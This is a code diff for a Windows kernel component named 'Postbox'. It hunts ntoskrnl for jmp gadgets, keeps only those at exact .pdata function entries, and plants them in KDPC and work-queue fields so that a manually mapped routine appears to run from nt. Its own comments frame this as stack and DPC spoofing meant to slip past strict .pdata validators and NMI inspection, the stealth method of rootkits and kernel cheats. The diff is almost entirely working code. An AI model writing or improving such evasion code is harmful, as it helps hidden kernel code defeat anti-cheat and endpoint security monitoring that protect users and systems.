@@ -1455,38 +1455,51 @@ static uint64_t PostboxNmiFindShadowJumpGadget(address Nt, uint64_t NtSize)
     return 0;
 }
 
-// A dispatch gadget that resolves to KDPC.DeferredContext at DPC entry.
-// At entry RCX = KDPC and RDX = DeferredContext, so FF E2 (jmp rdx) is the
-// smallest usable thunk; prefer the compiler's FF E2 CC (jmp rdx; int3) form
-// over a coincidental byte pair inside another instruction. Memory forms:
-// FF 61 20 (jmp [rcx+0x20]) and 48 8B 41 20 FF E0 (mov rax,[rcx+0x20]; jmp
-// rax). All three leave the dispatcher's return address on the stack, so the
-// real routine returns directly into nt.
-static uint64_t PostboxNmiFindDpcJumpGadget(address Nt, uint64_t NtSize)
+// First `jmp qword ptr [rcx]` (FF 21) or `jmp qword ptr [rcx+0]` (FF 61 00)
+// A gadget is only accepted when its address is an exact function entry in
+// nt's exception directory. Mid-function `jmp [rcx]`/`jmp [rdx]` bytes are
+// valid opcodes but a strict .pdata/RtlLookupFunctionEntry validator flags
+// them. The test-only POSTBOX_ALLOW_MID_FUNCTION_GADGETS switch bypasses this
+// check for lab builds.
+struct PostboxRuntimeFunction
 {
-    PostboxNmiSection Sections[16] = {};
-    const uint32_t Count = PostboxNmiExecSections(Nt, NtSize, Sections, 16);
-    for (uint32_t i = 0; i < Count; ++i)
+    uint32_t BeginAddress;
+    uint32_t EndAddress;
+    uint32_t UnwindInfoAddress;
+};
+static_assert(sizeof(PostboxRuntimeFunction) == 12, "RUNTIME_FUNCTION layout changed");
+
+static bool PostboxNtFunctionEntry(address Nt, uint64_t NtSize, uint64_t Address)
+{
+#ifdef POSTBOX_ALLOW_MID_FUNCTION_GADGETS
+    (void) Nt; (void) NtSize; (void) Address;
+    return true;
+#else
+    if (!Nt || !NtSize || Address < Nt || Address >= Nt + NtSize) return false;
+    const auto* Dos = (const _IMAGE_DOS_HEADER*) (uintptr_t) Nt;
+    if (Dos->e_magic != 0x5A4D) return false;
+    const auto* Nth = (const _IMAGE_NT_HEADERS64*)
+        ((const uint8_t*) (uintptr_t) Nt + Dos->e_lfanew);
+    if (Nth->Signature != 0x00004550) return false;
+    const auto& Dir = Nth->OptionalHeader.DataDirectory[3];   // EXCEPTION
+    if (!Dir.VirtualAddress || Dir.Size < sizeof(PostboxRuntimeFunction) ||
+        (uint64_t) Dir.VirtualAddress + Dir.Size > NtSize)
+        return false;
+    const auto* Entries = (const PostboxRuntimeFunction*)
+        ((const uint8_t*) (uintptr_t) Nt + Dir.VirtualAddress);
+    const uint32_t Want = (uint32_t) (Address - (uint64_t) (uintptr_t) Nt);
+    uint32_t Lo = 0, Hi = Dir.Size / sizeof(PostboxRuntimeFunction);
+    while (Lo < Hi)
     {
-        const uint8_t* P = (const uint8_t*) (uintptr_t) Sections[i].Va;
-        for (uint64_t j = 0; j + 2 < Sections[i].Size; ++j)
-            if (P[j] == 0xFF && P[j + 1] == 0xE2 && P[j + 2] == 0xCC)
-                return Sections[i].Va + j;
-        for (uint64_t j = 0; j + 2 < Sections[i].Size; ++j)
-            if (P[j] == 0xFF && P[j + 1] == 0x61 && P[j + 2] == 0x20)
-                return Sections[i].Va + j;
-        for (uint64_t j = 0; j + 5 < Sections[i].Size; ++j)
-            if (P[j] == 0x48 && P[j + 1] == 0x8B && P[j + 2] == 0x41 &&
-                P[j + 3] == 0x20 && P[j + 4] == 0xFF && P[j + 5] == 0xE0)
-                return Sections[i].Va + j;
-        for (uint64_t j = 0; j + 1 < Sections[i].Size; ++j)
-            if (P[j] == 0xFF && P[j + 1] == 0xE2)
-                return Sections[i].Va + j;
+        const uint32_t Mid = Lo + (Hi - Lo) / 2;
+        if (Entries[Mid].BeginAddress < Want) Lo = Mid + 1;
+        else Hi = Mid;
     }
-    return 0;
+    return Lo < Dir.Size / sizeof(PostboxRuntimeFunction) &&
+           Entries[Lo].BeginAddress == Want;
+#endif
 }
 
-// First `jmp qword ptr [rcx]` (FF 21) or `jmp qword ptr [rcx+0]` (FF 61 00)
 // in an executable nt section. ExpWorkerThread calls WorkerRoutine(Parameter)
 // with RCX = Parameter, so the work item can name an nt thunk and keep the
 // mapped entry in the detached context.
@@ -1499,10 +1512,16 @@ static uint64_t PostboxNmiFindWorkJumpGadget(address Nt, uint64_t NtSize)
         const uint8_t* P = (const uint8_t*) (uintptr_t) Sections[i].Va;
         for (uint64_t j = 0; j + 2 < Sections[i].Size; ++j)
             if (P[j] == 0xFF && P[j + 1] == 0x21)
-                return Sections[i].Va + j;
+            {
+                const uint64_t Gadget = Sections[i].Va + j;
+                if (PostboxNtFunctionEntry(Nt, NtSize, Gadget)) return Gadget;
+            }
         for (uint64_t j = 0; j + 2 < Sections[i].Size; ++j)
             if (P[j] == 0xFF && P[j + 1] == 0x61 && P[j + 2] == 0x00)
-                return Sections[i].Va + j;
+            {
+                const uint64_t Gadget = Sections[i].Va + j;
+                if (PostboxNtFunctionEntry(Nt, NtSize, Gadget)) return Gadget;
+            }
     }
     return 0;
 }
@@ -1521,11 +1540,17 @@ static uint64_t PostboxNmiFindDpcDerefGadget(address Nt, uint64_t NtSize)
         const uint8_t* P = (const uint8_t*) (uintptr_t) Sections[i].Va;
         for (uint64_t j = 0; j + 2 < Sections[i].Size; ++j)
             if (P[j] == 0xFF && P[j + 1] == 0x22)
-                return Sections[i].Va + j;
+            {
+                const uint64_t Gadget = Sections[i].Va + j;
+                if (PostboxNtFunctionEntry(Nt, NtSize, Gadget)) return Gadget;
+            }
         for (uint64_t j = 0; j + 4 < Sections[i].Size; ++j)
             if (P[j] == 0x48 && P[j + 1] == 0x8B && P[j + 2] == 0x02 &&
                 P[j + 3] == 0xFF && P[j + 4] == 0xE0)
-                return Sections[i].Va + j;
+            {
+                const uint64_t Gadget = Sections[i].Va + j;
+                if (PostboxNtFunctionEntry(Nt, NtSize, Gadget)) return Gadget;
+            }
     }
     return 0;
 }
@@ -3236,38 +3261,34 @@ static void PostboxDpcRoutine(void*, void*, void*, void*)
 // KDPC, so either gadget reaches the real routine while the dispatcher's
 // return address stays in nt. The routine ignores its arguments and reads
 // PostboxStatePtr.
-static void PostboxInstallDpcSpoof(PostboxState* S)
+static bool PostboxInstallDpcSpoof(PostboxState* S)
 {
-    if (!S) return;
+    if (!S || !S->Dpc || !S->WorkCtx) return false;
     const uint64_t Nt = S->NmiSanitize.NtBase;
     const uint64_t NtSize = S->NmiSanitize.NtSize;
-    if (!Nt || !NtSize) return;
-    const uint64_t Gadget = PostboxNmiFindDpcJumpGadget(Nt, NtSize);
-    if (!Gadget)
-    {
-        print(WARN("Postbox: DPC jump gadget not found"));
-        return;
-    }
+    if (!Nt || !NtSize) return false;
+    // Both used gadgets must be exact function entries with .pdata coverage
+    // (or the test-only override). Refuse to start rather than leave a mapped
+    // routine or a mid-function target in KDPC/WORK_QUEUE_ITEM.
     const uint64_t Deref = PostboxNmiFindDpcDerefGadget(Nt, NtSize);
-    if (Deref && S->WorkCtx)
+    if (!Deref)
     {
-        // KDPC.DeferredRoutine = nt `jmp [rdx]` thunk; DeferredContext points
-        // at the detached context's DpcEntry, which holds the mapped routine.
-        S->WorkCtx->DpcEntry = (uint64_t) (uintptr_t) &PostboxDpcRoutine;
-        S->Dpc->DeferredRoutine = (void*) (uintptr_t) Deref;
-        S->Dpc->DeferredContext = (void*) &S->WorkCtx->DpcEntry;
+        print(ERROR("Postbox: no function-entry DPC deref gadget"));
+        return false;
     }
-    else
-    {
-        // Fallback: the direct nt jump thunk still hides the KDPC field, but
-        // DeferredContext remains the mapped routine.
-        S->Dpc->DeferredRoutine = (void*) (uintptr_t) Gadget;
-        S->Dpc->DeferredContext = (void*) (uintptr_t) &PostboxDpcRoutine;
-    }
+    S->WorkCtx->DpcEntry = (uint64_t) (uintptr_t) &PostboxDpcRoutine;
+    S->Dpc->DeferredRoutine = (void*) (uintptr_t) Deref;
+    S->Dpc->DeferredContext = (void*) &S->WorkCtx->DpcEntry;
+
     S->WorkJump = PostboxNmiFindWorkJumpGadget(Nt, NtSize);
-    print(INFO("Postbox: DPC entry spoofed (%p deref %p), work entry thunk %p"),
-          (void*) (uintptr_t) Gadget, (void*) (uintptr_t) Deref,
-          (void*) (uintptr_t) S->WorkJump);
+    if (!S->WorkJump)
+    {
+        print(ERROR("Postbox: no function-entry work jump gadget"));
+        return false;
+    }
+    print(INFO("Postbox: DPC entry spoofed (deref %p), work entry thunk %p"),
+          (void*) (uintptr_t) Deref, (void*) (uintptr_t) S->WorkJump);
+    return true;
 }
 #endif
 
@@ -4151,8 +4172,18 @@ bool PostboxStart(const PostboxConfig* Config)
 #if defined(STACK_SPOOF) && defined(NMI_SANITIZE)
     // Must run after KeInitializeDpc: that call overwrites DeferredRoutine and
     // DeferredContext. The install only rewrites those two fields; the timer is
-    // armed afterwards through the normal path.
-    PostboxInstallDpcSpoof(PostboxStatePtr);
+    // armed afterwards through the normal path. A missing function-entry
+    // gadget fails the start closed instead of exposing mapped/mid-function
+    // targets in KDPC/WORK_QUEUE_ITEM.
+    if (!PostboxInstallDpcSpoof(PostboxStatePtr))
+    {
+        PostboxStartFailure = 40;
+        PostboxCancel();
+        PostboxFreeStage();
+        PostboxReleaseProcess();
+        PostboxFreeStatePage();
+        return false;
+    }
 #endif
 
     PostboxPeriodMs = 4;
